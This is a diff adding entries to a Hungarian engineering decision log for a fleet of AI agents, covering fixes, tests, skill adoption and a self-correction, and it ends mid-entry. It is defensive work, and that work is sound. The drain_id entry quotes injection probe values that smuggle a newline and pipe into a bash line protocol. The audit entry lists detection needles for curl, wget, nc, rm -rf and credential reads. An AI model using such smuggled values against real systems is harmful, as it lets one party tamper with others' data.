+**Nincs benne:** card 31509c92 (AGENT_TOKENS production flip) érintetlen, változatlanul blokkolt
+ezen a kártyán; `gate-closure-check.py`'s `_LANDING_LINE` (azonos `^\s*` alakú, de nem ezen a
+CLI-útvonalon) érintetlen; a többi, `gate_verdict_tokens.py`-n kívüli duplikált klasszifikátor
+(F5/F7/F8) migrálása is érintetlen.
+
+**Ki döntött:** CYBERED (NO-GO 43742); QA (FAIL 43744); CYBERSEC (NO-GO 43746, Fix-Direction +
+korrekció); MikroB (bounce-feloldás + egyesített kötelező lista, 43745/43748); backend
+(gyökérok-vizsgálat + javítás + mérés).
+
+**Hivatkozás:** kártya 2e10de7c; CYBERED NO-GO 43742; QA FAIL 43744; CYBERSEC NO-GO 43746; MikroB
+43745/43748; `store/gate_verdict_tokens.py`, `store/gate-closure-check.py`, `store/gate-verdict-
+protocol-check.py`, `src/web/kanban-gate-completeness-guard.ts`,
+`src/__tests__/kanban-gate-completeness-guard.test.ts`, `src/__tests__/auth-gate.test.ts`.
+
+## 2026-12-07 -- ensureFederationClaudeMdSection no-op MAIN-ra letiltott szövetség esetén (94dc4236, 7e202dbf nyitott tétel, Cybersec L3, RedHat F2)
+
+**Mi történt:** `ensureFederationClaudeMdSection()` minden boot/peer-mutáció alkalmával a MAIN
+ügynök git-követett gyökér `CLAUDE.md`-jét a LIVE szövetség-konfighoz igazítja. Ha a konfig
+letiltott, a kód korábban `ensureBlockInFile(CLAUDE.md, null, ...)`-ot hívott -- ez TÖRLI a blokkot,
+ha a committolt fájl már tartalmazza. A valós production telepítésen ez éppen egybeesik (ott a
+szövetség engedélyezett, a committolt fájl is azt tükrözi), de MINDEN MÁS checkoutban (eldobható
+worktree, friss klón, ez a saját kártya-worktree) a `store/federation.json` hiánya miatt a konfig
+alapból letiltott -- ugyanazon committolt fájlt futtatva a blokk minden boot/mutáció alkalmával
+törlődött, feleslegesen bepiszkítva a checkoutot. Ugyanaz az osztály, amit dc09da2f/f22ef741 a
+többi MAIN-szekcióíróra leírt, és amit 7e202dbf (`ensureFleetRosterSection`,
+`ensureThinChiefHandoffSection`) MAIN no-op-pal zárt le -- a federation-írónál akkor nyitva
+hagyva ("needs product/security judgment, not a silent patch").
+
+**Gyökér-ok:** a letiltott ág feltétel nélkül meghívta a fájlíró segédfüggvényt `block=null`-lal,
+ahelyett hogy a MAIN-fájlt egyáltalán ne érintette volna letiltott állapotban.
+
+**Javítás:** csak a LETILTOTT ág kapja a static-commit + MAIN no-op mintát: letiltva a
+`ensureBlockInFile` hívás MAIN-ra egyáltalán nem történik meg (a committolt szöveg statikusnak
+számít, futásidőben nem nyúlunk hozzá). Az ENGEDÉLYEZETT ág változatlan marad -- az az egyetlen
+eset, ahol a MAIN-fájlnak valódi, dinamikus adatot (élő peer-lista) kell tükröznie, amihez a
+letiltott esetnek nincs megfelelője.
+
+**Pin-zárás:** új teszt (`ensure-federation-section-disabled-no-strip.test.ts`) a valós függvényt
+hívja meg (mockolt `PROJECT_ROOT`, mockolt letiltott konfig) a committolt gyökér `CLAUDE.md`
+másolatán, és elvárja a byte-azonosságot + `changed === false`. A fix ELŐTT PIROS (mérve), UTÁNA
+ZÖLD (mérve).
+
+**Ellenőrzés:** `store/fleet-test.sh` célzott futás (9 fájl, a federation-onboarding és a MAIN-
+szekcióíró gyűjtő tesztek) 9 passed (9) | 100 passed (100); `tsc --noEmit` tiszta; teljes suite --
+lásd a kártya REVIEW kommentjét a pontos számért és a fán futott sháért.
+
+**Nincs benne:** a szövetség ENGEDÉLYEZETT ágának viselkedése (dinamikus peer-lista reconciliálás)
+változatlan, ezt a `claude-md-federation-block-committed-idempotent.test.ts` fedi már korábban is.
+
+**Ki döntött:** Cybersec (L3, komment 27415 a 7e202dbf-en), RedHat (F2, komment 27242 a f22ef741-en),
+MikroB (94dc4236 kártya, a 7e202dbf nyitott termékdöntés-kérdés lezárása); backend (gyökérok +
+javítás + mérés).
+
+**Hivatkozás:** kártya 94dc4236; kártya 7e202dbf; `src/web/federation/onboarding.ts`;
+`src/__tests__/ensure-federation-section-disabled-no-strip.test.ts`;
+`src/__tests__/federation-onboarding-isolation-guard.test.ts` (a defektus eredeti élő mérése);
+`src/__tests__/agent-scaffold-main-claude-md-zero-diff.test.ts` (a korábban "undecided" státusz
+dokumentálva).
+
+## 2026-12-08 -- Kártya d6a690e8 (Decepticon Phase 0, 0.4): a RedHat támadó-profil könyvtár a cybered seed saját skilljeként él, nem globálisan
+
+**Döntés:** hat támadó-profil (Scattered Spider, APT29, Lazarus/APT41 supply chain, FIN7, opportunista
+multi-tenant támadó, rosszindulatú tenant/insider) a `seed-fleet-agents/cybered/.claude/skills/adversary-profile-library/`
+alatt, a `seed-agents/cybered.md` "Assigned skills" listája hivatkozik rá. A szöveg újraírt, nem másolt;
+a Decepticon (Apache-2.0, `7dc600e21ab1c95def03165ef12342174da5e8f2`) csak a kiválasztáshoz volt olvasott forrás
+(ATTRIBUTIONS.md bejegyzés).
+
+**Miért nem globális:** a globális `~/.claude/skills` flotta-szintű hatású (Peti jóváhagyás kell, kutatási terv 15. pont 6.);
+ez a könyvtár csak a RedHat kapujához kell. A `store/skill-role-map.json` NINCS módosítva, mert az a provisioner
+forrása és flotta-szintű hatású lehet; az élő telepítéshez (a seed bemásolása az élő `agents/cybered/.claude/skills`-be)
+MikroB szinkron-lépése kell, és ezt a kártya nem hajtotta végre.
+
+**Határ:** minden detektálás (SS-D1.. MI-D6) JAVASLAT, egyik sincs telepítve. A profilok nem tartalmaznak malware-,
+phishing-kit-, pretext- vagy evasion-építési utasítást. skill-security-auditor lépések: PASS (nincs nem-ASCII, nincs
+vezérlőkarakter, nincs ignore-fájl, nincs URL, nincs futtatható fájl).
+
+**Ki döntött:** MikroB (kártya d6a690e8 brief), Peti (Decepticon Phase 0 jóváhagyás, Telegram 15432); RedHat (szerző).
+
+**Hivatkozás:** kártya d6a690e8, szülő kutatás 8d54745c, `store/research/decepticon-analysis.md` 11. fejezet.
+
+## 2026-12-07 -- drain_id charset cap + a boot-reconcile sweep `id|drain_id` sor-protokolljának megszüntetése (e48e12bf, CYBERSEC 42677 L-1/L-2, CYBERSEC2 42726 L-1/L-2/L-4/I-3)
+
+**Mi történt:** a cbeccdfc kártyán (Restart protocol F3, drain_id) mindkét gate GO-t adott,
+de LOW lelettel: `store/agent-boot-reconcile.sh` sweep-je egy `"id|drain_id"` sima szöveges sort
+épített minden drain-tagelt üzenetsorra, és `IFS='|' read`-del bontotta szét. A `drain_id` érték
+tetszőleges string (bármely `MESSAGE_DRAIN_DEVICE_IDS`-listás kulcs beírhatja), charset-korlát
+nélkül. CYBERSEC élő mérése: egy `99` nevű idegen üzenet-id sosem volt a pending listán, de egy
+`"x\n99|D"` drain_id -- ahol a `backend` agens állapot-sora `D` drain_id-t tárolt, elévülten --
+a sweep mégis lezárta a 99-es sort. CYBERSEC2 ugyanezt `"zz\n123|zz"`-vel reprodukálta. HC-1(d)
+(cbeccdfc, GO 42677) kimondottan kötötte az élesítést (eszköz-kulcs felvétele
+`MESSAGE_DRAIN_DEVICE_IDS`-be) ehhez a javításhoz.
+
+**A gyökérok:** a drain_id a sweepben SOHA nem volt validálva se a beíráskor, se a sorprotokoll
+elválasztásakor -- egy privilegizált szereplő tetszőleges tartalmú stringje két külön bash-szintű
+elválasztón (sortörés, `|`) ment keresztül, és bármelyik felbukkanása a stringben egy IDEGEN
+üzenet-id-t von a `mid` változóba.
+
+**A javítás (két réteg, egyik sem a másik helyett):**
+1. `src/web/routes/messages.ts`: új `DRAIN_ID_RX = /^[A-Za-z0-9._:-]{1,64}$/` a drain_id egyetlen
+   írási pontján (a `telegram-outbox.ts` `IDEMPOTENCY_KEY_RX`-ével azonos minta) -- sortörés és `|`
+   innentől sosem jut be egy ÚJ drain_id-be.
+2. `store/agent-boot-reconcile.sh`: a teljes per-sor elévültség-döntés EGY python-folyamatba került
+   (a pending-JSON-t stdin-en kapja, a drain_id-t ott, Python-objektumként hasonlítja össze --
+   SOHA nem metszi bash-be tokenként), és csak a már validált, tisztán numerikus üzenet-id-ket adja
+   vissza, soronként. A drain_id tehát strukturálisan nem tud bash-elválasztóként viselkedni, akkor
+   sem, ha egy régi/sérült állapot-sor vagy egy jövőbeli hiba miatt mégis bekerülne egy gyanús
+   karakter -- a védelem nem (csak) az 1. pontra épít.
+
+**Pin-hiányok zárása (CYBERSEC 42677 L-2):** két új selftest-eset +
+mutáció-bizonyíték `store/agent-boot-reconcile.selftest.sh`-ban: (37) egy valódi sortörést
+tartalmazó drain_id nem zár le idegen id-t (élő próba, CYBERSEC mérése szerint); (38) egy MÁSIK
+drain_id-t tartalmazó, elévült állapot-sor nem zár le semmit (M2 mutáns: az egyenlőség-ellenőrzés
+elhagyása pirosra fordítja); (39) egy nem-numerikus `started_at` fail-closed, nem fail-open (M4
+mutáns: a kivétel-ág elhagyása pirosra fordítja). Mind a négy eset ZÖLD a javítás után, és a
+mutáns-bizonyítékok PIROSAK a megfelelő védelem eltávolításával.
+
+**L-4 (CYBERSEC2, funkcionális, nem biztonsági):** egy felülírt (superseded) drain -- ha az
+ágens állapot-sora már egy ÚJABB drain_id-t tárol -- sosem kerül lezárásra a réginek szóló
+üzenet esetében, mert az állapot-fájl soronként egyetlen sort tart ágensenként, és egy réginek
+szóló tag nem bizonyítható elévültnek a jelenlegi sor ellen. Ez a BIZTONSÁGOS irányba hibázik
+(kézbesítés, nem elveszett élő parancs) -- CYBERSEC2 szerint ez a helyes irány, de dokumentálni
+kell, nem némán hagyni. Kódváltozás nem történt ehhez: a meglévő egy-sor-ágensenkénti
+állapotmodell (cbeccdfc, plan 41735 R3) szándékos egyszerűsítés, egy harmadik "superseded" állapot
+bevezetése külön kártyát igényelne, ha a jövőben szükséges lesz.
+
+**Mellékesen (CYBERSEC2 42726 L-1):** `src/web/fleet-drain-state.ts`'s `writeDrainRow` sima
+`writeFileSync`-et használt a megosztott állapot-fájlra; egy megszakított írás az ÖSSZES ágens
+sorát megsérthette volna. Áttéve a már meglévő `atomicWriteFileSync` (temp fájl + rename) helperre,
+ugyanazzal a mintával, amit a `dashboard-token`/`CLAUDE.md`/telegram-access.json ír.
+
+**Ellenőrzés:** `store/agent-boot-reconcile.selftest.sh` teljes futás ZÖLD (minden korábbi eset +
+4 új eset + 2 mutáns-bizonyíték), `npx tsc --noEmit` tiszta. `store/fleet-test.sh` teljes futás:
+lásd a kártya REVIEW kommentjét a pontos számért és a fán futott sháért.
+
+**Nincs benne:** HC-1(c) (eszköz-kulcs felvétele `MESSAGE_DRAIN_DEVICE_IDS`-be, valódi leállási
+dry-run) érintetlen, MikroB döntése, parent 2658f4f8-on marad; a "superseded drain" harmadik
+állapotának bevezetése érintetlen (lásd L-4 fent).
+
+**Ki döntött:** CYBERSEC (GO 42677, L-1/L-2 lelet); CYBERSEC2 (GO 42726, L-1/L-2/L-4/I-3 lelet);
+MikroB (kör-összevonás, komment 42728); backend (javítás + mérés).
+
+**Hivatkozás:** kártya e48e12bf (parent 2658f4f8); cbeccdfc CYBERSEC GO 42677; cbeccdfc CYBERSEC2
+GO 42726; MikroB 42728; `src/web/routes/messages.ts`, `src/web/fleet-drain-state.ts`,
+`src/web/atomic-write.ts`, `store/agent-boot-reconcile.sh`,
+`store/agent-boot-reconcile.selftest.sh`.
+
+## 2026-12-07 -- drain_id charset cap HTTP-szintű teszt + mutáció-bizonyíték (e48e12bf, 2. kör, QA FAIL 43759 / CYBERED F-1 43760 / QA2 FAIL 43761 / CYBERSEC HC-1 43762)
+
+**Mi történt:** a fenti (6faa2d101) kör után mind a négy gate ugyanazt a hiányt jelezte: a
+`DRAIN_ID_RX` 400-as elutasítása és a 400-elsőbbség a 403 device-key-check előtt a route-kódban
+MÁR megvolt, de nem volt rá HTTP-szintű (`POST /api/messages`) teszt, csak a boot-reconcile
+sweep-re.
+
+**Javítás:** teszt-only delta. `src/__tests__/drain-broadcast-auth.test.ts`-ben új `describe`
+blokk: 6 probe (`it.each`: cybersec/cybersec2 probe, sortörés, szóköz, 65 karakter, non-ASCII) ->
+400, semmi nem íródik; pontosan 64 karakter -> 200; egy UNLISTED device key + érvénytelen
+drain_id egyszerre -> 400 (nem 403), ami CYBERSEC HC-1(b) sorrendi követelményét HTTP-szinten
+pinneli.
+
+**Mutáció-bizonyíték (CYBERSEC HC-1(a)):** négy mutáns élőben lefuttatva a `DRAIN_ID_RX`
+ellenőrzésen (R1 törlés, R2 bármilyen karakterre szélesítés, R3 a 64-es sapka elvétele, R4 záró
+sortörés engedése) -- mind PIROSRA fordult, majd visszaállítva ZÖLD. A végső fa
+(`git diff dcbd18fa9e4057363e51c91f4ee5bcb05485813d HEAD --stat`) tartalmilag azonos a
+mutáció-mentes állapottal; a mutáns/revert commitok a GIT-PROTECT-GUARD miatt a történelemben
+maradnak, de nulla tartalmi különbséget hordoznak.
+
+**Ellenőrzés:** célzott vitest (6 fájl, 105 teszt, korábban 97 volt), selftest wrapper
+(1 passed | 204 skipped), `tsc --noEmit` tiszta, teljes `fleet-test.sh` (1605 fájl | 3 skip,
+58069 teszt | 163 skip, exit 0) -- pontos számok és Gate-SHA a kártya REVIEW kommentjében.
+
+**Nincs benne:** HC-1(c) és a "superseded drain" harmadik állapota továbbra is érintetlen (lásd
+fent). CYBERSEC L-1..L-4 LOW/INFO leletei ebben a körben sem kerültek javításra -- nem voltak
+Fix-Direction részei.
+
+**Ki döntött:** QA (FAIL 43759), CYBERED (GO-with-F1 43760), QA2 (FAIL 43761), CYBERSEC
+(GO-conditional-HC-1 43762) -- mind egy hiányra konvergálva; backend (teszt + mutáció-bizonyíték).
+
+**Hivatkozás:** kártya e48e12bf (parent 2658f4f8); QA 43759; CYBERED 43760; QA2 43761; CYBERSEC
+43762; `src/__tests__/drain-broadcast-auth.test.ts`.
+
+## 2026-12-08 -- Kártya 4193b50a: explicit --agent minden élő, nem-gate ügynök shared-memory-inject hookjában
+
+**Döntés:** a 13 élő, nem-gate ügynök (`backend`, `backend2`, `backend3`, `elemzo`, `fron-ted`,
+`fron-teddy`, `fullstack`, `jogasz`, `marketing`, `penzugy`, `prompty`, `teszter`, `videooo`)
+`agents/<név>/.claude/settings.json` SessionStart hookja mostantól explicit `--agent <név>`
+argumentumot kap a `shared-memory-inject.py` hívásban, ugyanúgy, mint a 5 gate-ügynök (kártya
+7b12182a, változatlan). A `store/session-memory-inject-agents.json` `_gate_exclusion` megjegyzése
+kiegészült a cybersec2 névvel (korábban is ki volt zárva, csak nem volt leírva), és új
+`_non_gate_agent_arg` megjegyzést kapott. A README.md "Saját kurált memória injektálása" sora
+egy mondattal kiegészült a gate-kizárásról és az explicit `--agent` azonosításról.
+
+**Miért:** a `_agent_id_from_cwd()` a SessionStart cwd `agents/<név>` szegmensébõl vonja le az
+azonosságot; nem-kanonikus cwd-ből (gate-worktree, `marveen-agent-worktrees/<név>`, élő klón
+gyökere) ez None-ra, majd "fleet"-re esik vissza, ami helytelen agent-azonosítást eredményez az
+own-curated memória lekérdezésben és a felbontási naplóban. Az 5 gate-ügynöknél ez biztonsági
+kérdés volt (669b7f92 F-N1); a többi 13 ügynöknél nem kizárási kérdés (õk sosem voltak a
+shared-tier kizárásban), hanem azonosítás-robusztusság: ugyanaz a mechanizmus, egységesen minden
+élő ügynökre.
+
+**Mérve:** a hook-script valós futtatása (nem csak konfig-grep) nem-kanonikus cwd-ből
+(`cwd_had_agents_segment=false`) mind a 13 ügynökre + fullstack-ra: `resolved_agent=<helyes név>`,
+`used_explicit_agent_arg=true` minden sorban (`store/shared-memory-inject-agent-resolution.jsonl`).
+
+**Nincs benne:** `src/web/agent-scaffold.ts` `ensureSharedMemoryInject()` (új nem-gate ügynök
+onboarding-sablonja) továbbra is `--agent` NÉLKÜL drótozza be a hookot egy jövőbeli új ügynöknél --
+ezt a kártya nem javította, a mellette álló komment szándékosan ezt az állapotot írja le, és
+EZUTÁN már ELAVULT ehhez a döntéshez képest. Külön kártya kell, ha ezt is frissíteni kell.
+
+**Ki döntött:** MikroB (kártya 4193b50a brief); forrás a cybersec2 CYBERSEC GO (komment 21098,
+msg 13401) a 44091907-en, amely a gate-roster kötelező --agent bekötését kérte, és "(a)" pontban
+followed-up kártyát kért az off-repo élő bekötésre; ez a kártya a bekötést a nem-gate agentekre is
+kiterjesztette, MikroB saját scope-döntése szerint.
+
+**Hivatkozás:** kártya 4193b50a; kártya 44091907 (eredeti lelet, RedHat 669b7f92 F-N1); kártya
+7b12182a (gate-roster fix, korábbi); `scripts/hooks/shared-memory-inject.py`; `README.md`
+("Saját kurált memória injektálása" sor); `store/session-memory-inject-agents.json`.
+
+## 2026-12-08 -- Kártya 4f47f8bb: 03d48dab F1/F2 INFO leletek lezárása -- GH_TOKEN szándékos kivétel, nem hiányzó pin
+
+**Döntés:** F2 (3 pin nélküli TOKEN-betöltő): `declare +x DASH_TOKEN` hozzáadva install-linux.sh és
+install-macos.sh-hoz (ugyanaz a minta, mint a többi betöltőn). `scripts/github-pr-monitor.sh` GH_TOKEN-je
+SZÁNDÉKOSAN kimaradt a pinelésből -- a fájl explicit `export GH_TOKEN`-t ad, mert a később futó `gh pr
+list`/`gh repo view`/`gh pr view` hívások a `gh` CLI-n keresztül KIZÁRÓLAG a környezeti változóból olvasnak
+auth-tokent; a `declare +x` itt nem egy szivárgást zárna le, hanem elrontaná a PR-monitorozást. Helyette egy
+teszt rögzíti a FORDÍTOTT invariánst (GH_TOKEN-nek exportáltnak KELL maradnia), dokumentálva, hogy ez tudatos
+kivétel, nem elfelejtett eset.
+
+F1 (agent-regex karakterkészlet pin): a shipped regex (`^[a-z0-9-]+$`) már helyes volt, élő hiba nem volt --
+F1 egy teszt-lefedettségi rés (mutáció-érzékenység hiánya) volt. Két új eset a selftestbe (`..`, `a/b`), ami a
+WhiteHat2 által mért M7/M8 mutánsokat (pont/perjel engedése a karakterkészletben) most már elfogja.
+
+**Miért nem egyszerű "pinelj mindent":** a card leírása és a helyi-LLM draft is vakon ugyanazt a mintát kérte
+volna rá GH_TOKEN-re is -- a tényleges kód elolvasása (nem a kártya szövegéből kitalálva) mutatta meg, hogy ez
+itt hibát okozna, nem fixet.
+
+**Ellenőrzés:** store/skill-dispatch-hint.selftest.sh 12/12 zöld (+2); src/__tests__/token-export-attribute-guard.test.ts
+45/45 zöld (+3); tsc --noEmit tiszta. Mutáció-verifikáció mindkét F1 mutánsra (M7, M8) és az F2 install-linux.sh
+pin-törlésére: mind piros a megfelelő új teszttel, majd zöld a visszaállítás után -- lásd a kártya REVIEW kommentjét.
+
+**Nincs benne:** scripts/github-pr-monitor.sh kódja nem módosult (csak olvasva/tesztelve); nincs új token-tárolás.
+
+**Ki döntött:** backend2 (gyökérok-vizsgálat + fix + mérés); cybersec (eredeti F1/F2 INFO lelet, 03d48dab CYBERSEC GO).
+
+**Hivatkozás:** kártya 4f47f8bb; szülő-lelet kártya 03d48dab (Gate-SHA db0064ba); install-linux.sh; install-macos.sh;
+scripts/github-pr-monitor.sh; store/skill-dispatch-hint.sh; store/skill-dispatch-hint.selftest.sh;
+src/__tests__/token-export-attribute-guard.test.ts.
+
+## 2026-12-09 -- Kártya 8f42d1b7: Gemini calls "ismeretlen" sor unrated-száma eltért a két összesítő táblán
+
+**Döntés:** a hiba a FE-ben volt, nem a backend bucketing-ben. `src/web/routes/gemini-calls.ts` buildSummary()
+helyesen köti az üres/hiányzó `model`/`taskType` mezőt az `'ismeretlen'` bucket-kulcshoz
+(`coerceString(c.model) || 'ismeretlen'`), és a `calls`/`ok`/`error`/`blocked` számok ezen a bucketen
+helyesek voltak mindkét táblán. A `web/app-gemini-calls.js` `geminiSummaryEntries()` viszont az
+`unrated`/`avgScore` értéket NEM a backend bucketből veszi (szándékosan, hogy a táblák sose térjenek el a
+hívás-logtól), hanem a `calls` tömbből szűri `c[field] === key` egyezéssel -- és ott `c.model`/`c.taskType`
+a nyers, NEM normalizált érték (`''`, nem `'ismeretlen'`), ezért a szűrés sosem talált egyezést az
+`'ismeretlen'` kulcsra. A per-feladattípus táblán a 154 sor `feladattipus` mezője `'kod'` volt (nem hiányzott),
+ezért ott a hiba nem volt látható -- csak a per-modell táblán, ahol a mező valóban hiányzott.
+
+**Javítás:** egyetlen `bucketKey(value) => value || 'ismeretlen'` helper a `geminiSummaryEntries()`-en belül,
+mindkét szűrés (`rated`, `unrated`) ezt hívja a nyers mezőérték helyett -- pontosan ugyanaz a normalizáció,
+mint a backend buildSummary()-jében, egy helyen tartva.
+
+**Ellenőrzés:** új regressziós teszt (`src/__tests__/gemini-calls-widget.test.ts`, "ismeretlen" bucket
+leírás) hiányzó `model`/`taskType` mezős sorokra rögzíti, hogy az unrated szám egyezik a sorok számával
+mindkét táblán, és egy harmadik teszt azt, hogy egy VALÓDI `'ismeretlen'` string modell is helyesen
+illeszkedik a saját bucketjére (nem csak az üres mező fallback-je). Teljes suite: store/fleet-test.sh
+(lásd a kártya REVIEW kommentjét a sha-val).
+
+**Nincs benne:** a log-formátum és a régi, modell nélküli sorok nem változtak (azok visszamenőlegesen
+nem helyreállíthatók, a kártya szerint kívül esik a scope-on).
+
+**Ki döntött:** fron-ted (gyökérok-vizsgálat + fix + regressziós teszt); MikroB (dispatch, eredeti
+megfigyelés Peti 15441/15444 alapján).
+
+**Hivatkozás:** kártya 8f42d1b7; src/web/routes/gemini-calls.ts; web/app-gemini-calls.js;
+src/__tests__/gemini-calls-widget.test.ts.
+
+## 2026-12-09 -- Kártya 212ab4fb: ECC slice 3, typescript-patterns skill adoptálva (SKILL.md, no code)
+
+**Döntés:** az ECC `skills/typescript-patterns/SKILL.md`-t (23.6 KB, pin `4adeee6732a12d1540f49a4d50a38ce8c97f9a53`,
+MIT (c) Affaan Mustafa) a store/quarantine-ecc/ecc-delta-report.md #3 tétele (ADAPT, "compare with
+engineering-standards first") szerint diffeltem a fleet `engineering-standards` és
+`kodminosegi-alapelvek` szabályai ellen. MÉRVE: egyik sem fed le TypeScript-specifikus
+típusrendszer-mintát (strict tsconfig, narrowing, discriminated union, generikusok, Result-típus,
+modulhatár-irány) -- az engineering-standards 10 kategóriája architektúra/security/infra/QA/
+adat/reziliencia/titkok/observability/kódhigiénia szintű, nem nyelv-specifikus; a
+kodminosegi-alapelvek 15 pontja folyamat-/fegyelem-szabály, nem típus-minta. Ezért a tartalom
+majdnem szó szerint átvéve, csak a frontmatter (hooks/permissions nem volt az eredetiben, nincs
+mit lecsupaszítani) és a "Related Skills" szakasz igazítva a flotta saját skilljeire
+(`karpathycoder`, `hexagonal-architecture`, `module-spec-design`, `engineering-standards` --
+az eredeti `nestjs-patterns`/`frontend-patterns`/`prisma-patterns` hivatkozás nálunk nem létezik).
+
+**Dedup:** [DEDUP-PREFILTER] a kártyán jelzett lehetséges duplikátum (54763eb4, "Clean-room jogi
+checklist") NEM létezik a kanbanon (API: üres találat) -- hamis pozitív, eltérő téma is lett
+volna (jogi checklist vs TS típus-minta). Saját grep a seed-skills/*/SKILL.md és a globális
+skillek ellen (`strict.*tsconfig`, `noUncheckedIndexedAccess`, `discriminated union`,
+`assertNever`, `Result<T`): nulla egyezés -- nincs meglévő flotta-skill ugyanerről a témáról,
+tehát új skill, nem egy meglévőbe olvasztás.
+
+**Biztonsági audit (skill-security-auditor):** PASS. `command grep -rnEia` a teljes needle-
+készlettel (curl/wget/nc/eval/exec/child_process/subprocess/rm -rf/chmod/settings.json/
+.credentials/BEARER/api-key/token/password/ssh/mnt-c/claude -p/unpinned npx@/blob-main) --
+az összes egyezés a `nc ` minta hamis pozitívja volt az "async" szón belül (a,s,y,n,c,szóköz
+tartalmazza az "nc " alsztringet), nincs valós hálózati hívás, hitelesítő-adat-olvasás,
+fájlrendszer-határsértés vagy obfuszkáció. Nincs `.gitignore`/`.ignore`/`.rgignore` a staging
+mappában. A dokumentált `npx tsc/vitest/eslint/prettier` parancsok a projekt SAJÁT, már telepített
+devDependency-jét futtatják (nincs verzió-pinelés egy már telepített lokális binárison, nem
+regisztry-telepítés) -- a delta-report #3 tétele ezt már informatívan jelezte, nem tiltásként.
+
+**Landolás helye (FONTOS, eltér a szokásos marveen-land.sh-tól):** az adoptált ECC-skillek
+(lásd a már korábban landolt `hexagonal-architecture` precedense) KÖZVETLENÜL az egyes
+ügynökök SAJÁT, git-ignorolt `.claude/skills/` mappájába kerülnek (`.gitignore:167 /agents/`),
+NEM a repóba commitolt `seed-skills/`-be -- ezért ennek a kártyának nincs git Gate-SHA-ja a
+skill-fájlra, csak ehhez a DECISIONS.md bejegyzéshez (ami a tracked repóban van, saját
+`card/212ab4fb` worktree-ben). Hat cél-ügynök, pontosan a hexagonal-architecture mintájával
+egyezően: backend, backend2, backend3, fullstack (backend szerepek) + fron-ted, fron-teddy
+(a kártya "fron-ted/fron-teddy" kérése). Mind a hat helyen azonos tartalom, 595 sor.
+
+**Nincs benne:** semmilyen kód/script a skillben (csak dokumentáció-minta, `references/*.md`
+fájl nem kellett, a teljes tartalom elfér egy SKILL.md-ben); nem futott semmi az ECC
+quarantine-tree-ből (csak olvasva, exec-bit nélküli inert szövegként).
+
+**Ki döntött:** fron-ted (diff + audit + adoptálás); Peti (eredeti jóváhagyás, Telegram 15350,
+'Mehet' a 15349 terven); MikroB (dispatch, delta-report szerzője).
+
+**Hivatkozás:** kártya 212ab4fb; szülő-kártya e0ef72a1; store/quarantine-ecc/ecc-delta-report.md
+(#3 tétel); agents/{backend,backend2,backend3,fullstack,fron-ted,fron-teddy}/.claude/skills/
+typescript-patterns/SKILL.md; ECC pin 4adeee6732a12d1540f49a4d50a38ce8c97f9a53.
+
+## 2026-12-09 -- Kártya 212ab4fb: helyreigazítás -- a fenti "Dedup" szakasz MEASURED állítása hamis volt
+
+**Döntés:** a fenti bejegyzés "Dedup" szakasza ("[DEDUP-PREFILTER] a kártyán jelzett lehetséges
+duplikátum (54763eb4...) NEM létezik a kanbanon (API: üres találat)") HAMIS, és QA (komment 43915)
+helyesen fogta meg: a kártya LÉTEZIK (`GET /api/kanban/54763eb4` -> valós kártya, "Clean-room jogi
+checklist és átnézési lépés az elemzo specjeihez", status=done, archived_at=1796749681). A sort
+nem törlöm/írom át (append-only napló), ehelyett itt helyreigazítom.
+
+**Gyökérok (MÉRVE):** a korábbi dedup-ellenőrzés a `GET /api/kanban` (paraméter nélküli, alap)
+listát kérdezte le, és abban a kártyát nem találta -- de ez a végpont ALAPÉRTELMEZÉSBEN kihagyja
+az archivált kártyákat (`includeArchived` nélkül mérve: 783 kártya a listában, 54763eb4 NINCS
+benne; `?includeArchived=true`-val mérve: 4130 kártya, 54763eb4 BENNE van). A kártya `status=done`
+és `archived_at` mezővel rendelkezik, tehát pontosan ebbe a kategóriába esik. A "nem létezik" tehát
+egy téves végpont-/szűrő-választás eredménye volt, nem a kártya valódi hiánya.
+
+**Helyes dedup-alap:** a tényleges dedup-DÖNTÉS (nincs valódi duplikátum, a két kártya más témát
+old meg: jogi clean-room checklist vs TypeScript típus-minta skill) a fenti bejegyzésben leírt,
+tartalom-alapú grep-en nyugszik (`seed-skills/*/SKILL.md` ellen `strict.*tsconfig`,
+`noUncheckedIndexedAccess`, `discriminated union`, `assertNever`, `Result<T` mintákra, nulla
+egyezés) -- ezt cybersec2 (komment 43914) és qa2 (komment 43917) egymástól függetlenül
+reprodukálta és megerősítette. A hamis volt kizárólag a "miért gondoltam, hogy 54763eb4 nem is
+létezik" indoklás, nem a végső döntés.
+
+**Miért nem elég a kártya-leírásból kitalálni:** rule 4g (tény vs tipp) pont ezt a hibát hivatott
+elkapni -- egy API-hívás eredményét MEASURED-ként állítani anélkül, hogy a hívás saját
+alapértelmezett szűrését (archivált kártyák kihagyása) számításba vettem volna. A téves állítás egy
+git-tracked, állandó naplóba (ez a fájl) került be -- ez a súlyosbító tényező, amiért QA FAIL-t
+adott rá, nem csak egy kommentben lett volna hiba.
+
+**Ellenőrzés:** `GET /api/kanban/54763eb4` -> 200, valós kártya-objektum (seq 3375, title, status,
+archived_at mind megvan); `GET /api/kanban` (alap) -> 783 elem, 54763eb4 hiányzik; `GET
+/api/kanban?includeArchived=true` -> 4130 elem, 54763eb4 benne van. Mindhárom mérés ebben a
+sessionben futott, 2026-12-09-én.
+
+**Nincs benne:** a skill tartalma, a biztonsági audit, a landolás helye és a tényleges dedup-DÖNTÉS
+nem változik -- ezeket QA (43915), cybersec2 (43914) és qa2 (43917) is a helyes alapon
+(tartalom-grep) megerősítette, függetlenül a hibás indoklástól.
+
+**Nyitott kérdés (QA jelezte, nem zárom le itt):** a `GET /api/kanban` alapértelmezett
+archivált-kihagyása egy tooling-csapda -- egy jövőbeli VALÓS duplikátum-ellenőrzés is hamisan "nem
+létezik"-et adhat, ha a célkártya archivált/done, és a hívó nem adja meg `includeArchived=true`-t.
+Ezt nem ez a kártya kezeli (scope: ECC typescript-patterns adoptálása), hanem jelzésre kerül MikroB
+felé, hogy a dedup-prefilter eszköz/eljárás kapjon `includeArchived=true`-t alapértelmezésként.
+
+**Ki döntött:** fron-ted (a hibás állítás szerzője és a helyreigazítás szerzője); QA (a hiba
+felfedezője, komment 43915, QA FAIL); qa2 és cybersec2 (a helyes dedup-alap független megerősítése).
+
+**Hivatkozás:** kártya 212ab4fb; QA FAIL komment 43915; CYBERSEC GO komment 43914; QA2 PASS komment
+43917; a fenti (helyesbített) 2026-12-09 "ECC slice 3" bejegyzés.
+
+## 2026-12-09 -- Kártya 5a12a502: Gemini nappali mód -- a Ghost tick route=claude mellett is valódi Gemini-t hív; a 60%-os GPU-util kapu gyakori-hívó hiánya fixelve
+
+**Döntés:** `gemini-orchestrator.ts`-ben új `invocationMode` paraméter (`'quota-bridge'` alap |
